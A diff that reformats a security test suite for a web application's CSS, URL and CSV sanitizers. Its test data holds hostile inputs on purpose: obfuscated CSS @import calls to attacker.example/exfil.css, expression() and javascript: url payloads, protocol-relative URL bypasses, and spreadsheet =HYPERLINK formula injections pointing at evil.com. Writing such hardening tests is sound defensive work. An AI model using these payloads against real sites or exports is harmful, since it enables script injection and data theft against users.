@@ -32,7 +32,7 @@ describe("Area B — CSS, HTML, URI & CSV XSS/injection hardening", () => {
 
     const obfuscated =
       "@\\69 mport url('https://evil.example/x.css'); " +
-      "@\\i\\m\\p\\o\\r\\t \"https://attacker.example/exfil.css\"; " +
+      '@\\i\\m\\p\\o\\r\\t "https://attacker.example/exfil.css"; ' +
       "p{width:expre/**/ssion(alert(1));behavior:url(#default#time2);" +
       "background:\\u\\r\\l(javascript:alert(1));" +
       "list-style-image:u\\r\\l(javascript:alert(2));" +
@@ -55,13 +55,14 @@ describe("Area B — CSS, HTML, URI & CSV XSS/injection hardening", () => {
 
     const approvedMediaCss =
       "body { background-image: url('https://media.scripe.org/tenants/bg.png'); }";
-    expect(sanitizeCss(approvedMediaCss)).toContain("url('https://media.scripe.org/tenants/bg.png')");
+    expect(sanitizeCss(approvedMediaCss)).toContain(
+      "url('https://media.scripe.org/tenants/bg.png')",
+    );
 
     const apiFilesCss = "body { background-image: url('/api/files/logo-1.webp'); }";
     expect(sanitizeCss(apiFilesCss)).toContain("url('/api/files/logo-1.webp')");
 
-    const rasterDataCss =
-      "body { background-image: url('data:image/png;base64,iVBORw0KGgo='); }";
+    const rasterDataCss = "body { background-image: url('data:image/png;base64,iVBORw0KGgo='); }";
     expect(sanitizeCss(rasterDataCss)).toContain("url('data:image/png;base64,iVBORw0KGgo=')");
 
     const arbitraryPathCss = "body { background-image: url('/arbitrary/track.png'); }";
@@ -129,7 +130,7 @@ describe("Area B — CSS, HTML, URI & CSV XSS/injection hardening", () => {
     expect(validateUrl("data:text/html,<script>1</script>")).toBe(false);
     expect(validateUrl("https://admin.scripe.org/reports/1")).toBe(true);
     expect(sanitizeHttpUrl("/api/v1/downloads/1", { allowRelative: true })).toBe(
-      "/api/v1/downloads/1"
+      "/api/v1/downloads/1",
     );
     expect(sanitizeHttpUrl("//evil.example", { allowRelative: true })).toBeNull();
     expect(sanitizeHttpUrl("/\\evil.example", { allowRelative: true })).toBeNull();
@@ -203,7 +204,7 @@ describe("Area B — CSS, HTML, URI & CSV XSS/injection hardening", () => {
       "+1+1",
       "-1+1",
       "@SUM(1,2)",
-      "\t=HYPERLINK(\"http://evil.com\")",
+      '\t=HYPERLINK("http://evil.com")',
       "\uFEFF=1+1",
       " \r\n=1+1",
     ];
@@ -220,7 +221,7 @@ describe("Area B — CSS, HTML, URI & CSV XSS/injection hardening", () => {
       tenantName: "Ahly",
       filters: {},
       columns: [{ header: "Name", key: "name" }],
-      data: [{ name: "=HYPERLINK(\"https://evil.example\",\"Click\")" }, { name: "SafeName" }],
+      data: [{ name: '=HYPERLINK("https://evil.example","Click")' }, { name: "SafeName" }],
     });
     expect(csv).toContain("\"'=HYPERLINK");
     expect(csv).toContain("\nSafeName");
